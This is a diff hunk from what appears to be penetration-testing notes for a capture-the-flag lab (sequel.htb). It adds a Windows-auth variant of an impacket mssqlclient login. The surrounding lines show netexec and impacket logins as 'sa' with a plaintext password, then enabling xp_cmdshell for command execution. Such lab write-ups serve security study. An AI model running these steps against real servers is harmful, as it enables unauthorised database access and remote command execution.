@@ -154,6 +154,8 @@ nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' --local-auth
 
 # Connect to database (same clients experience)
 mssqlclient.py 'sa:MSSQLP@ssw0rd!@10.129.232.128'
+mssqlclient.py 'sa:MSSQLP@ssw0rd!@10.129.232.128' -windows-auth
+
 impacket-mssqlclient sequel.htb/'sa:MSSQLP@ssw0rd!'@10.129.232.128
 > enable_xp_cmdshell
 > RECONFIGURE
